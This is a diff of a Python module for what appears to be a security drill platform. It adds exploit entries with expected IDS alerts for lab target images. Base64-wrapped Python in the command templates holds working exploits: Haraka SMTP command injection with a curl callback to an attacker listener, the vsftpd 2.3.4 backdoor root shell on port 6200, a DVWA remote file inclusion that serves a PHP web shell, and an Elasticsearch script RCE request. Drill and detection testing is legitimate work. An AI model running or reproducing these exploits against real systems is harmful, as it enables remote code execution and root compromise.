@@ -38,6 +38,26 @@ CSLE_MACHINE = {
         'command_template': "bash -c 'curl -s -X POST http://{target_ip}:9200/_search -H \"Content-Type: application/json\" --data-binary @- <<JSON\n{\"size\":1,\"script_fields\":{\"exp\":{\"script\":\"java.lang.Math.class.forName(\\\"java.lang.Runtime\\\").getRuntime().exec(\\\"id\\\").getText()\"}}}\nJSON'",
         'success_judge': 'uid=',
     },
+    # CVE-2016-1000282 Haraka SMTP（2026-12-02 C6 新增；非 CSLE 复刻，不带 csle 前缀——键=条目名，路由按 exploit_id）
+    # base64 包裹 python3 投递脚本（引号免疫）：本机起 18080 监听 + smtplib 投递 MSF 同款双层 zip，
+    # payload=靶机 curl 回连 /DRILL_RCE_OK；监听把收到的请求行原样打印到 stdout（judge 子串判定）。
+    # 盲打：服务端 450 'Error unpacking archive' 仅为触发信号，判据只认回连标记（C6-0 实测通过）。
+    'ExploitHarakaRce': {
+        'command_template': 'echo IiIiRXhwbG9pdEhhcmFrYVJjZSDmlLvlh7vkvqfmipXpgJLohJrmnKzvvIjlvIDlj5HniYjvvIzot5HlnKjmlLvlh7voioLngrkgcHl0aG9uM++8iQrnnJ/lrp7mqKHmnb8gPSDmnKzmlofku7YgYmFzZTY0IOWQjueUsSBzZWQg5pu/5o2iIF9fVElQX18g4oaSIOebruaghyBJUO+8jOe7jyBiYXNlNjQgLWQgfCBweXRob24zIOaJp+ihjOOAggrmtYHnqIs6IOi1t+acrOWcsCBIVFRQIOebkeWQrCgxODA4MCkg4oaSIOWPkeeOsOacrOacuumdouWQkeebruagh+eahCBJUCDihpIgTVNGIOWQjOasvuWPjCB6aXAg5oqV6YCSIOKGkgogICAgICBwYXlsb2FkPeebruagh+acuiBjdXJsIOWbnui/niDihpIg55uR5ZCs5pS25Yiw6K+35rGC6KGM5Y6f5qC35omT5Y2w77yIanVkZ2Ug6Z2gIHN0ZG91dCDlh7rnjrAgRFJJTExfUkNFX09L77yJCuS4jeiHquaJk+WNsOagh+iusO+8jOadnOe7neWBh+aIkOWKn++8mzE1cyDnqpflj6PmlLbkuI3liLDlm57ov57ljbPpnZnpu5jpgIDlh7rvvIjlpoLlrp4gRkFJTO+8ieOAggoiIiIKaW1wb3J0IHNtdHBsaWIsIHNvY2tldCwgdGhyZWFkaW5nLCB0aW1lLCB6aXBmaWxlCmZyb20gZW1haWwubWltZS5hcHBsaWNhdGlvbiBpbXBvcnQgTUlNRUFwcGxpY2F0aW9uCmZyb20gZW1haWwubWltZS5tdWx0aXBhcnQgaW1wb3J0IE1JTUVNdWx0aXBhcnQKZnJvbSBlbWFpbC5taW1lLnRleHQgaW1wb3J0IE1JTUVUZXh0CmZyb20gaW8gaW1wb3J0IEJ5dGVzSU8KClRBUkdFVCA9ICdfX1RJUF9fJyAgICAgICAgICAjIHNlZCDljaDkvY0KQ0FMTEJBQ0tfUE9SVCA9IDE4MDgwCldBSVRfU0VDT05EUyA9IDE1CgoKZGVmIGJ1aWxkX3ppcChjbWQpOgogICAgZGVmIG1rKGVudHJpZXMpOgogICAgICAgIGIgPSBCeXRlc0lPKCkKICAgICAgICB6ZiA9IHppcGZpbGUuWmlwRmlsZShiLCAnYScsIHppcGZpbGUuWklQX0RFRkxBVEVELCBGYWxzZSkKICAgICAgICBmb3IgbmFtZSwgZGF0YSBpbiBlbnRyaWVzOgogICAgICAgICAgICB6Zi53cml0ZXN0cihuYW1lLCBkYXRhKQogICAgICAgIGZvciB6IGluIHpmLmZpbGVsaXN0OgogICAgICAgICAgICB6LmNyZWF0ZV9zeXN0ZW0gPSAwCiAgICAgICAgemYuY2xvc2UoKQogICAgICAgIHJldHVybiBiLmdldHZhbHVlKCkKICAgIGlubmVyID0gbWsoWygnaGFyYWtpcmkudHh0JywgJ2xvcmVtIGlwc3VtIGRvbG9yIHNpdCBhbWV0JyldKQogICAgcmV0dXJuIG1rKFsoJ2EiOyVzO2VjaG8gImEuemlwJyAlIGNtZCwgaW5uZXIpXSkKCgpjbGFzcyBMaXN0ZW5lcih0aHJlYWRpbmcuVGhyZWFkKToKICAgIGRhZW1vbiA9IFRydWUKCiAgICBkZWYgcnVuKHNlbGYpOgogICAgICAgIHNydiA9IHNvY2tldC5zb2NrZXQoKQogICAgICAgIHNydi5zZXRzb2Nrb3B0KHNvY2tldC5TT0xfU09DS0VULCBzb2NrZXQuU09fUkVVU0VBRERSLCAxKQogICAgICAgIHNydi5iaW5kKCgnMC4wLjAuMCcsIENBTExCQUNLX1BPUlQpKQogICAgICAgIHNydi5saXN0ZW4oNCkKICAgICAgICBzcnYuc2V0dGltZW91dChXQUlUX1NFQ09ORFMgKyAzMCkgICMg6KaG55uW5pyN5Yqh56uvIGJzZHRhciAzMHMg5aSE55CG56qX5Y+j77yINDUwIOaZmuWIsOaXtuebkeWQrOS7jea0u+edgO+8iQogICAgICAgIHdoaWxlIFRydWU6CiAgICAgICAgICAgIHRyeToKICAgICAgICAgICAgICAgIGNvbm4sIF8gPSBzcnYuYWNjZXB0KCkKICAgICAgICAgICAgZXhjZXB0IHNvY2tldC50aW1lb3V0OgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGV4Y2VwdCBPU0Vycm9yOgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGNvbm4uc2V0dGltZW91dCgzKQogICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICByZXEgPSBjb25uLnJlY3YoMjA0OCkuZGVjb2RlKCd1dGYtOCcsICdyZXBsYWNlJykuc3BsaXQoJ1xyXG4nKVswXQogICAgICAgICAgICAgICAgaWYgcmVxOgogICAgICAgICAgICAgICAgICAgIHByaW50KHJlcSkKICAgICAgICAgICAgICAgICAgICByZXR1cm4gICMg5pS25Yiw5Zue6L+e5qCH6K6w5Y2z5pS25belCiAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246CiAgICAgICAgICAgICAgICBwYXNzCiAgICAgICAgICAgIGZpbmFsbHk6CiAgICAgICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICAgICAgY29ubi5jbG9zZSgpCiAgICAgICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgICAgICAgICAgICAgIHBhc3MKCgpkZWYgbG9jYWxfaXBfdG93YXJkKGRzdCk6CiAgICBzID0gc29ja2V0LnNvY2tldCgpCiAgICB0cnk6CiAgICAgICAgcy5jb25uZWN0KChkc3QsIDI1KSkKICAgICAgICByZXR1cm4gcy5nZXRzb2NrbmFtZSgpWzBdCiAgICBmaW5hbGx5OgogICAgICAgIHMuY2xvc2UoKQoKCmRlZiBtYWluKCk6CiAgICBsaXAgPSBsb2NhbF9pcF90b3dhcmQoVEFSR0VUKQogICAgcGF5bG9hZCA9ICdjdXJsIC1zIC0tbWF4LXRpbWUgMTAgaHR0cDovLyVzOiVkL0RSSUxMX1JDRV9PSycgJSAobGlwLCBDQUxMQkFDS19QT1JUKQogICAgTGlzdGVuZXIoKS5zdGFydCgpCgogICAgbXNnID0gTUlNRU11bHRpcGFydCgpCiAgICBtc2dbJ1N1YmplY3QnXSA9ICdoYXJha2lyaScKICAgIG1zZ1snRnJvbSddID0gJ2Zvb0BleGFtcGxlLmNvbScKICAgIG1zZ1snVG8nXSA9ICdhZG1pbkBsb2NhbGhvc3QnCiAgICBtc2cuYXR0YWNoKE1JTUVUZXh0KCdoYXJha2lyaScpKQogICAgcGFydCA9IE1JTUVBcHBsaWNhdGlvbihidWlsZF96aXAocGF5bG9hZCksIE5hbWU9J2hhcmFraXJpLnppcCcpCiAgICBwYXJ0WydDb250ZW50LURpc3Bvc2l0aW9uJ10gPSAnYXR0YWNobWVudDsgZmlsZW5hbWU9ImhhcmFraXJpLnppcCInCiAgICBtc2cuYXR0YWNoKHBhcnQpCgogICAgcyA9IHNtdHBsaWIuU01UUChUQVJHRVQsIDI1LCB0aW1lb3V0PTIwKQogICAgdHJ5OgogICAgICAgIHMuc2VuZG1haWwoJ2Zvb0BleGFtcGxlLmNvbScsIFsnYWRtaW5AbG9jYWxob3N0J10sIG1zZy5hc19zdHJpbmcoKSkKICAgICAgICBwcmludCgnWypdIG1haWwgYWNjZXB0ZWQgKDI1MCknKQogICAgZXhjZXB0IHNtdHBsaWIuU01UUERhdGFFcnJvciBhcyBlcnI6CiAgICAgICAgcHJpbnQoJ1sqXSBzbXRwICVzOiAlcycgJSAoZXJyLnNtdHBfY29kZSwgKGVyci5zbXRwX2Vycm9yIG9yIGInJylbOjEyMF0pKQogICAgZmluYWxseToKICAgICAgICB0cnk6CiAgICAgICAgICAgIHMucXVpdCgpCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICAgICAgcGFzcwogICAgdGltZS5zbGVlcChXQUlUX1NFQ09ORFMpCgoKaWYgX19uYW1lX18gPT0gJ19fbWFpbl9fJzoKICAgIG1haW4oKQo= | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
+        'success_judge': 'DRILL_RCE_OK',
+    },
+    # CVE-2011-2523（2026-12-03 C7 新增）：vsftpd 2.3.4 后门（2011 发布 tarball 供应链污染）。
+    # 靶标镜像 target-vsftpd:v1 由 C7-1 构建（ubuntu 22.04 + 干净 2.3.4 源码 snapshot sha256 b466edf9 + 原版 infection.diff）。
+    'ExploitVsftpdBackdoor': {
+        'command_template': 'echo IiIiQ1ZFLTIwMTEtMjUyMyB2c2Z0cGQgMi4zLjQg5ZCO6Zeo5Yip55So77yI5o6I5p2DIENPUkUg5rKZ566x5ryU57uD77yJCuW6j+WIl++8mlVTRVIg5ZCrICc6KScgKyBQQVNT77yI54m55p2D55m75b2V6Lev5b6EIHN0cl9jb250YWluc19zcGFjZSDmo4DmtYvlkb3kuK3vvIkKICAgICAg4oaSIOmdtuacuiB2c2Zfc3lzdXRpbF9leHRyYSDnu5EgNjIwMCByb290IHNoZWxsIOKGkiDmlLvlh7vkvqfov54gNjIwMCDlj5EgaWQK5Yik5o2u77ya6L6T5Ye65ZCrIHVpZD0wKHJvb3QpCiIiIgppbXBvcnQgc29ja2V0CmltcG9ydCB0aW1lCgpUSVAgPSAnX19USVBfXycgICAgICAgICAgIyBzZWQg5pu/5o2i5Li655uu5qCHIElQCkJBQ0tET09SX1BPUlQgPSA2MjAwCgpzID0gc29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKChUSVAsIDIxKSwgOCkKcy5zZXR0aW1lb3V0KDUpCnByaW50KCdbKl0gYmFubmVyOicsIHMucmVjdigxMjApLmRlY29kZShlcnJvcnM9J3JlcGxhY2UnKS5zdHJpcCgpKQpzLnNlbmQoYidVU0VSIHg6KVxyXG4nKQp0aW1lLnNsZWVwKDAuMykKcy5zZW5kKGInUEFTUyBkcmlsbFxyXG4nKQp0cnk6CiAgICBzLnJlY3YoMTIwKQpleGNlcHQgRXhjZXB0aW9uOgogICAgcGFzcwpzLmNsb3NlKCkKCnRpbWUuc2xlZXAoMS41KQpvdXQgPSBiJycKdHJ5OgogICAgYiA9IHNvY2tldC5jcmVhdGVfY29ubmVjdGlvbigoVElQLCBCQUNLRE9PUl9QT1JUKSwgOCkKICAgIGIuc2V0dGltZW91dCg1KQogICAgYi5zZW5kKGInaWQ7IHVuYW1lIC1tOyBleGl0XG4nKQogICAgdGltZS5zbGVlcCgxKQogICAgd2hpbGUgVHJ1ZToKICAgICAgICBjaHVuayA9IGIucmVjdigxMDI0KQogICAgICAgIGlmIG5vdCBjaHVuazoKICAgICAgICAgICAgYnJlYWsKICAgICAgICBvdXQgKz0gY2h1bmsKZXhjZXB0IEV4Y2VwdGlvbiBhcyBlcnI6CiAgICBwcmludCgnWyFdIDYyMDAgZmFpbDonLCBlcnIpCnByaW50KCdbNjIwMF0nLCBvdXQuZGVjb2RlKGVycm9ycz0ncmVwbGFjZScpLnN0cmlwKCkpCg== | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
+        'success_judge': 'uid=0',
+    },
+    # 文件包含 RFI（2026-12-03 C8 新增）：DVWA fi 缺陷形态复刻，无 CVE（配置类缺陷）→ 清单显式预写 exploit_id。
+    # 靶标镜像 target-dvwa-fi:v1 由 C8-1 构建（ubuntu 22.04 + apache2 + php8.1 + allow_url_include=On）。
+    'ExploitDvwaRfi': {
+        'command_template': 'echo IiIi5paH5Lu25YyF5ZCrIFJGSSDliKnnlKjvvIhEVldBIGZpIOe8uumZt+W9ouaAgemdtuagh++8jOaOiOadgyBDT1JFIOaymeeusea8lOe7g++8iQrluo/liJfvvJrmlLvlh7vkvqfkuLTml7YgSFRUUCDmnI3liqHmiZjnrqEgc2hlbGwudHh077yIPD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz7vvIkKICAgICAg4oaSIOivt+axgumdtuaghyAvZmkvaW5kZXgucGhwP3BhZ2U9aHR0cDovLzzmlLvlh7vkvqc+Ojxwb3J0Pi9zaGVsbC50eHQmY21kPWlkCiAgICAgIOKGkiBpbmNsdWRlIOi/nOeoi+a6kOeggeaJp+ihjO+8jHN5c3RlbSDovpPlh7rlkIzmraXlm57mmL7vvIhhcGFjaGUg5LulIHd3dy1kYXRhIOi/kOihjO+8iQrliKTmja7vvJrlk43lupTlkKsgdWlkPQoiIiIKaW1wb3J0IGh0dHAuc2VydmVyCmltcG9ydCBzb2NrZXQKaW1wb3J0IHNvY2tldHNlcnZlcgppbXBvcnQgdGhyZWFkaW5nCmltcG9ydCB0aW1lCmltcG9ydCB1cmxsaWIucmVxdWVzdAoKVElQID0gJ19fVElQX18nICAgICAgICAgICMgc2VkIOabv+aNouS4uuebruaghyBJUApQT1JUID0gODgwOAoKCmRlZiBsb2NhbF9pcF90b3dhcmQoZHN0KToKICAgIHMgPSBzb2NrZXQuc29ja2V0KCkKICAgIHRyeToKICAgICAgICBzLmNvbm5lY3QoKGRzdCwgODApKQogICAgICAgIHJldHVybiBzLmdldHNvY2tuYW1lKClbMF0KICAgIGZpbmFsbHk6CiAgICAgICAgcy5jbG9zZSgpCgoKbGlwID0gbG9jYWxfaXBfdG93YXJkKFRJUCkKCgpjbGFzcyBIYW5kbGVyKGh0dHAuc2VydmVyLkJhc2VIVFRQUmVxdWVzdEhhbmRsZXIpOgogICAgZGVmIGRvX0dFVChzZWxmKToKICAgICAgICBib2R5ID0gYic8P3BocCBzeXN0ZW0oJF9HRVRbImNtZCJdKTsgPz4nCiAgICAgICAgc2VsZi5zZW5kX3Jlc3BvbnNlKDIwMCkKICAgICAgICBzZWxmLnNlbmRfaGVhZGVyKCdDb250ZW50LVR5cGUnLCAndGV4dC9wbGFpbicpCiAgICAgICAgc2VsZi5zZW5kX2hlYWRlcignQ29udGVudC1MZW5ndGgnLCBzdHIobGVuKGJvZHkpKSkKICAgICAgICBzZWxmLmVuZF9oZWFkZXJzKCkKICAgICAgICBzZWxmLndmaWxlLndyaXRlKGJvZHkpCgogICAgZGVmIGxvZ19tZXNzYWdlKHNlbGYsICphcmdzKToKICAgICAgICBwYXNzCgoKc3J2ID0gc29ja2V0c2VydmVyLlRDUFNlcnZlcigoJzAuMC4wLjAnLCBQT1JUKSwgSGFuZGxlcikKdGhyZWFkaW5nLlRocmVhZCh0YXJnZXQ9c3J2LnNlcnZlX2ZvcmV2ZXIsIGRhZW1vbj1UcnVlKS5zdGFydCgpCnByaW50KCdbKl0gaG9zdGluZyBzaGVsbC50eHQgYXQgaHR0cDovLyVzOiVkL3NoZWxsLnR4dCcgJSAobGlwLCBQT1JUKSkKCnVybCA9ICdodHRwOi8vJXMvZmkvaW5kZXgucGhwP3BhZ2U9aHR0cDovLyVzOiVkL3NoZWxsLnR4dCZjbWQ9aWQnICUgKFRJUCwgbGlwLCBQT1JUKQp0cnk6CiAgICByZXNwID0gdXJsbGliLnJlcXVlc3QudXJsb3Blbih1cmwsIHRpbWVvdXQ9MTIpCiAgICBwcmludCgnW3Jlc3BdJywgcmVzcC5yZWFkKCkuZGVjb2RlKGVycm9ycz0ncmVwbGFjZScpLnN0cmlwKCkpCmV4Y2VwdCBFeGNlcHRpb24gYXMgZXJyOgogICAgcHJpbnQoJ1shXSBmYWlsOicsIGVycikKc3J2LnNodXRkb3duKCkK | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
+        'success_judge': 'uid=',
+    },
 }
 
 
@@ -208,6 +228,41 @@ CSLE_EXPLOIT_ENTRIES = {
         'expected_alerts': ['DRILL 1:1000104（_search script_fields getRuntime 特征, 9200）'],
         'simulation_steps': '1',
     },
+    # CVE-2016-1000282（2026-12-02 C6 新增）：Haraka SMTP attachment 插件命令注入。
+    # 靶标镜像 target-haraka:v1 由 C6-1 构建（node:8-slim + Haraka 2.7.0 + bsdtar + tmp 依赖）。
+    'ExploitHarakaRce': {
+        'action_name': 'ExploitHarakaRce',
+        'label': 'Haraka SMTP 命令注入利用',
+        'description': 'CVE-2016-1000282 靶标（target-haraka, 25 smtp, Haraka 2.7.0 attachment 插件启用）',
+        'exploit_id': 'haraka-rce',
+        'cve': ['CVE-2016-1000282'],
+        'command_template': 'echo IiIiRXhwbG9pdEhhcmFrYVJjZSDmlLvlh7vkvqfmipXpgJLohJrmnKzvvIjlvIDlj5HniYjvvIzot5HlnKjmlLvlh7voioLngrkgcHl0aG9uM++8iQrnnJ/lrp7mqKHmnb8gPSDmnKzmlofku7YgYmFzZTY0IOWQjueUsSBzZWQg5pu/5o2iIF9fVElQX18g4oaSIOebruaghyBJUO+8jOe7jyBiYXNlNjQgLWQgfCBweXRob24zIOaJp+ihjOOAggrmtYHnqIs6IOi1t+acrOWcsCBIVFRQIOebkeWQrCgxODA4MCkg4oaSIOWPkeeOsOacrOacuumdouWQkeebruagh+eahCBJUCDihpIgTVNGIOWQjOasvuWPjCB6aXAg5oqV6YCSIOKGkgogICAgICBwYXlsb2FkPeebruagh+acuiBjdXJsIOWbnui/niDihpIg55uR5ZCs5pS25Yiw6K+35rGC6KGM5Y6f5qC35omT5Y2w77yIanVkZ2Ug6Z2gIHN0ZG91dCDlh7rnjrAgRFJJTExfUkNFX09L77yJCuS4jeiHquaJk+WNsOagh+iusO+8jOadnOe7neWBh+aIkOWKn++8mzE1cyDnqpflj6PmlLbkuI3liLDlm57ov57ljbPpnZnpu5jpgIDlh7rvvIjlpoLlrp4gRkFJTO+8ieOAggoiIiIKaW1wb3J0IHNtdHBsaWIsIHNvY2tldCwgdGhyZWFkaW5nLCB0aW1lLCB6aXBmaWxlCmZyb20gZW1haWwubWltZS5hcHBsaWNhdGlvbiBpbXBvcnQgTUlNRUFwcGxpY2F0aW9uCmZyb20gZW1haWwubWltZS5tdWx0aXBhcnQgaW1wb3J0IE1JTUVNdWx0aXBhcnQKZnJvbSBlbWFpbC5taW1lLnRleHQgaW1wb3J0IE1JTUVUZXh0CmZyb20gaW8gaW1wb3J0IEJ5dGVzSU8KClRBUkdFVCA9ICdfX1RJUF9fJyAgICAgICAgICAjIHNlZCDljaDkvY0KQ0FMTEJBQ0tfUE9SVCA9IDE4MDgwCldBSVRfU0VDT05EUyA9IDE1CgoKZGVmIGJ1aWxkX3ppcChjbWQpOgogICAgZGVmIG1rKGVudHJpZXMpOgogICAgICAgIGIgPSBCeXRlc0lPKCkKICAgICAgICB6ZiA9IHppcGZpbGUuWmlwRmlsZShiLCAnYScsIHppcGZpbGUuWklQX0RFRkxBVEVELCBGYWxzZSkKICAgICAgICBmb3IgbmFtZSwgZGF0YSBpbiBlbnRyaWVzOgogICAgICAgICAgICB6Zi53cml0ZXN0cihuYW1lLCBkYXRhKQogICAgICAgIGZvciB6IGluIHpmLmZpbGVsaXN0OgogICAgICAgICAgICB6LmNyZWF0ZV9zeXN0ZW0gPSAwCiAgICAgICAgemYuY2xvc2UoKQogICAgICAgIHJldHVybiBiLmdldHZhbHVlKCkKICAgIGlubmVyID0gbWsoWygnaGFyYWtpcmkudHh0JywgJ2xvcmVtIGlwc3VtIGRvbG9yIHNpdCBhbWV0JyldKQogICAgcmV0dXJuIG1rKFsoJ2EiOyVzO2VjaG8gImEuemlwJyAlIGNtZCwgaW5uZXIpXSkKCgpjbGFzcyBMaXN0ZW5lcih0aHJlYWRpbmcuVGhyZWFkKToKICAgIGRhZW1vbiA9IFRydWUKCiAgICBkZWYgcnVuKHNlbGYpOgogICAgICAgIHNydiA9IHNvY2tldC5zb2NrZXQoKQogICAgICAgIHNydi5zZXRzb2Nrb3B0KHNvY2tldC5TT0xfU09DS0VULCBzb2NrZXQuU09fUkVVU0VBRERSLCAxKQogICAgICAgIHNydi5iaW5kKCgnMC4wLjAuMCcsIENBTExCQUNLX1BPUlQpKQogICAgICAgIHNydi5saXN0ZW4oNCkKICAgICAgICBzcnYuc2V0dGltZW91dChXQUlUX1NFQ09ORFMgKyAzMCkgICMg6KaG55uW5pyN5Yqh56uvIGJzZHRhciAzMHMg5aSE55CG56qX5Y+j77yINDUwIOaZmuWIsOaXtuebkeWQrOS7jea0u+edgO+8iQogICAgICAgIHdoaWxlIFRydWU6CiAgICAgICAgICAgIHRyeToKICAgICAgICAgICAgICAgIGNvbm4sIF8gPSBzcnYuYWNjZXB0KCkKICAgICAgICAgICAgZXhjZXB0IHNvY2tldC50aW1lb3V0OgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGV4Y2VwdCBPU0Vycm9yOgogICAgICAgICAgICAgICAgcmV0dXJuCiAgICAgICAgICAgIGNvbm4uc2V0dGltZW91dCgzKQogICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICByZXEgPSBjb25uLnJlY3YoMjA0OCkuZGVjb2RlKCd1dGYtOCcsICdyZXBsYWNlJykuc3BsaXQoJ1xyXG4nKVswXQogICAgICAgICAgICAgICAgaWYgcmVxOgogICAgICAgICAgICAgICAgICAgIHByaW50KHJlcSkKICAgICAgICAgICAgICAgICAgICByZXR1cm4gICMg5pS25Yiw5Zue6L+e5qCH6K6w5Y2z5pS25belCiAgICAgICAgICAgIGV4Y2VwdCBFeGNlcHRpb246CiAgICAgICAgICAgICAgICBwYXNzCiAgICAgICAgICAgIGZpbmFsbHk6CiAgICAgICAgICAgICAgICB0cnk6CiAgICAgICAgICAgICAgICAgICAgY29ubi5jbG9zZSgpCiAgICAgICAgICAgICAgICBleGNlcHQgRXhjZXB0aW9uOgogICAgICAgICAgICAgICAgICAgIHBhc3MKCgpkZWYgbG9jYWxfaXBfdG93YXJkKGRzdCk6CiAgICBzID0gc29ja2V0LnNvY2tldCgpCiAgICB0cnk6CiAgICAgICAgcy5jb25uZWN0KChkc3QsIDI1KSkKICAgICAgICByZXR1cm4gcy5nZXRzb2NrbmFtZSgpWzBdCiAgICBmaW5hbGx5OgogICAgICAgIHMuY2xvc2UoKQoKCmRlZiBtYWluKCk6CiAgICBsaXAgPSBsb2NhbF9pcF90b3dhcmQoVEFSR0VUKQogICAgcGF5bG9hZCA9ICdjdXJsIC1zIC0tbWF4LXRpbWUgMTAgaHR0cDovLyVzOiVkL0RSSUxMX1JDRV9PSycgJSAobGlwLCBDQUxMQkFDS19QT1JUKQogICAgTGlzdGVuZXIoKS5zdGFydCgpCgogICAgbXNnID0gTUlNRU11bHRpcGFydCgpCiAgICBtc2dbJ1N1YmplY3QnXSA9ICdoYXJha2lyaScKICAgIG1zZ1snRnJvbSddID0gJ2Zvb0BleGFtcGxlLmNvbScKICAgIG1zZ1snVG8nXSA9ICdhZG1pbkBsb2NhbGhvc3QnCiAgICBtc2cuYXR0YWNoKE1JTUVUZXh0KCdoYXJha2lyaScpKQogICAgcGFydCA9IE1JTUVBcHBsaWNhdGlvbihidWlsZF96aXAocGF5bG9hZCksIE5hbWU9J2hhcmFraXJpLnppcCcpCiAgICBwYXJ0WydDb250ZW50LURpc3Bvc2l0aW9uJ10gPSAnYXR0YWNobWVudDsgZmlsZW5hbWU9ImhhcmFraXJpLnppcCInCiAgICBtc2cuYXR0YWNoKHBhcnQpCgogICAgcyA9IHNtdHBsaWIuU01UUChUQVJHRVQsIDI1LCB0aW1lb3V0PTIwKQogICAgdHJ5OgogICAgICAgIHMuc2VuZG1haWwoJ2Zvb0BleGFtcGxlLmNvbScsIFsnYWRtaW5AbG9jYWxob3N0J10sIG1zZy5hc19zdHJpbmcoKSkKICAgICAgICBwcmludCgnWypdIG1haWwgYWNjZXB0ZWQgKDI1MCknKQogICAgZXhjZXB0IHNtdHBsaWIuU01UUERhdGFFcnJvciBhcyBlcnI6CiAgICAgICAgcHJpbnQoJ1sqXSBzbXRwICVzOiAlcycgJSAoZXJyLnNtdHBfY29kZSwgKGVyci5zbXRwX2Vycm9yIG9yIGInJylbOjEyMF0pKQogICAgZmluYWxseToKICAgICAgICB0cnk6CiAgICAgICAgICAgIHMucXVpdCgpCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICAgICAgcGFzcwogICAgdGltZS5zbGVlcChXQUlUX1NFQ09ORFMpCgoKaWYgX19uYW1lX18gPT0gJ19fbWFpbl9fJzoKICAgIG1haW4oKQo= | base64 -d | sed "s/__TIP__/{target_ip}/g" | python3 -',
+        'success_criteria': '攻击侧监听(18080)收到靶机回连 GET /DRILL_RCE_OK——attachment 插件把 ZIP 条目名 a";<cmd>;echo "a.zip 拼进 bsdtar 命令执行（盲打，450 仅为触发信号）',
+        'expected_alerts': ['DRILL 1:1000110（靶机回连标记 DRILL_RCE_OK，主检测）', 'DRILL 1:1000111（SMTP 附件 harakiri.zip 预利用启发式）'],
+        'simulation_steps': '1',
+    },
+    # CVE-2011-2523（2026-12-03 C7 新增）：vsftpd 2.3.4 后门——用户名 ':)' 触发 6200 root shell，序列与 MSF/nmap 同款。
+    'ExploitVsftpdBackdoor': {
+        'action_name': 'ExploitVsftpdBackdoor',
+        'label': 'vsftpd 2.3.4 后门利用',
+        'description': 'CVE-2011-2523 靶标（target-vsftpd, 21 ftp, vsftpd 2.3.4 带原版后门）',
+        'exploit_id': 'vsftpd-234-backdoor',
+        'cve': ['CVE-2011-2523'],
+        'success_criteria': '6200 端口 shell 返回 uid=0(root)——USER 含 ":)" + PASS 触发 vsf_sysutil_extra 绑 6200（与 MSF vsftpd_234_backdoor / nmap ftp-vsftpd-backdoor.nse 同序列）',
+        'expected_alerts': ['DRILL 1:1000112（FTP USER 命令 ":)" 触发特征, 21 端口, 主检测）', 'DRILL 1:1000113（6200 后门通道建立特征）'],
+        'simulation_steps': '1',
+    },
+    # 文件包含 RFI（2026-12-03 C8 新增）：DVWA fi 缺陷形态（page 参数未过滤 include）——攻击侧托管 shell.txt，system 输出同步回显。
+    'ExploitDvwaRfi': {
+        'action_name': 'ExploitDvwaRfi',
+        'label': '文件包含 RFI 利用',
+        'description': 'RFI 靶标（target-dvwa-fi, 80 http, /fi/index.php page 参数 include，allow_url_include=On）',
+        'exploit_id': 'dvwa-rfi',
+        'cve': [],
+        'success_criteria': 'HTTP 响应回显 uid=（www-data 权限）——攻击侧托管 shell.txt 被靶标 include 执行 system([cmd])',
+        'expected_alerts': ['DRILL 1:1000114（RFI 请求特征 page=http, 80 端口, 主检测）', 'DRILL 1:1000115（靶机回拉托管文件特征）'],
+        'simulation_steps': '1',
+    },
 }
 
 
@@ -221,7 +276,8 @@ class ActionMapping(BaseModel):
 def catalog():
     record = repo.read(COLLECTION, CATALOG)
     if record is None:
-        defaults = {'revision': 3, 'reference_seeded': True, 'exploit_seeded': True, 'items': {
+        defaults = {'revision': 3, 'reference_seeded': True, 'exploit_seeded': True,
+                    'exploit_split_v2': True, 'items': {
             'HttpServiceCheck': {
                 'action_name': 'HttpServiceCheck',
                 'label': 'HTTP 服务验证',
@@ -229,7 +285,6 @@ def catalog():
             },
         }}
         _add_reference_entries(defaults)
-        _add_exploit_entries(defaults)
         return defaults
     # 引擎字段（CYBORG_ENTRIES）与 exploit 条目同理：代码是唯一权威来源，随版本无条件刷新
     # （非落库——catalog 读路径直补，存量库零迁移；2026-11-30）
@@ -242,17 +297,27 @@ def catalog():
         elif any(entry.get(k) != v for k, v in fields.items()):
             entry.update(dict(fields))
             refreshed = True
-    if record.get('reference_seeded') and record.get('exploit_seeded') and not refreshed:
+    # 2026-12-03 口径拆分（用户定稿）：exploit 选择器不再混入动作字典——
+    # 字典只保留九动作+legacy；exploit_id 改由靶标清单发布（services.exploit_id）
+    stale = [n for n, e in record['items'].items()
+             if n not in CYBORG_ENTRIES and n not in REFERENCE_ACTIONS and n.startswith('Exploit')]
+    pending_split = bool(stale) or not record.get('exploit_split_v2')
+    if record.get('reference_seeded') and record.get('exploit_seeded') and not refreshed and not pending_split:
         return record
     with repo.transaction():
         record = repo.read(COLLECTION, CATALOG)
         migrated = False
+        if pending_split:
+            for n in [n for n in record['items'] if n not in CYBORG_ENTRIES
+                      and n not in REFERENCE_ACTIONS and n.startswith('Exploit')]:
+                record['items'].pop(n, None)
+            record['exploit_split_v2'] = True
+            migrated = True
         if not record.get('reference_seeded'):
             _add_reference_entries(record)
             record['reference_seeded'] = True
             migrated = True
         if not record.get('exploit_seeded'):
-            _add_exploit_entries(record)
             record['exploit_seeded'] = True
             migrated = True
         if migrated:
@@ -310,13 +375,28 @@ def entry_for(record, action_name):
     return merged, None
 
 
-def route_exploit(record, exploit_id):
-    """exploit_id → ExploitCsle* 内部选择器条目（无则 None）。"""
+def route_exploit(record=None, exploit_id=None):
+    """exploit_id → 内部选择器条目（无则 None）。
+    2026-12-03 口径拆分：选择器不再进动作字典——执行字典就在本模块
+    （CSLE_EXPLOIT_ENTRIES + CSLE_MACHINE 覆盖合并），与 catalog items 解耦。"""
     if not exploit_id:
         return None
-    for item in record['items'].values():
-        if item.get('exploit_id') == exploit_id and item.get('command_template'):
-            return dict(item)
+    for name, entry in CSLE_EXPLOIT_ENTRIES.items():
+        if entry.get('exploit_id') == exploit_id:
